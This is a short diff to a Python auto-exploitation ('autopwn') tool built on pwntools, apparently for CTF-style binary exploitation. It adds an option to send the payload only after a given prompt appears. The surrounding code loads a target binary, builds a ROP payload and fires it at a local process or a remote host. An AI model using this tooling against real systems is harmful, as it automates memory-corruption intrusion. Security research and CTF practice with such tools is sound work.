@@ -48,7 +48,7 @@ def parse_remote(remote):
     return host, int(port)
 
 
-def cmd_auto(path, remote=None, libc=None, off_len=200):
+def cmd_auto(path, remote=None, libc=None, off_len=200, after=None):
     hdr("autopwn")
     try:
         pelf, mini = load_binary(path)
@@ -83,10 +83,10 @@ def cmd_auto(path, remote=None, libc=None, off_len=200):
         generate_exploit(path, "exploit.py", host, port, libc=libc)
         return
 
-    _run(path, strat, wins, remote, off_len)
+    _run(path, strat, wins, remote, off_len, after)
 
 
-def _run(path, strat, wins, remote, off_len):
+def _run(path, strat, wins, remote, off_len, after=None):
     from pwn import ELF, ROP, context, flat, p64  # lazy: heavy import
     from pwn import process, remote as pwn_remote
     context.log_level = "error"
@@ -133,9 +133,12 @@ def _run(path, strat, wins, remote, off_len):
     except Exception as e:
         bad(f"could not start the target: {e}")
         return
-    info("firing payload...")
+    info(f"firing payload (after {after!r})..." if after else "firing payload...")
     try:
-        io.sendline(payload)
+        if after:
+            io.sendlineafter(after.encode("latin-1"), payload)
+        else:
+            io.sendline(payload)
         data = io.recvall(timeout=3)
     except Exception as e:
         warn(f"I/O ended ({e})")
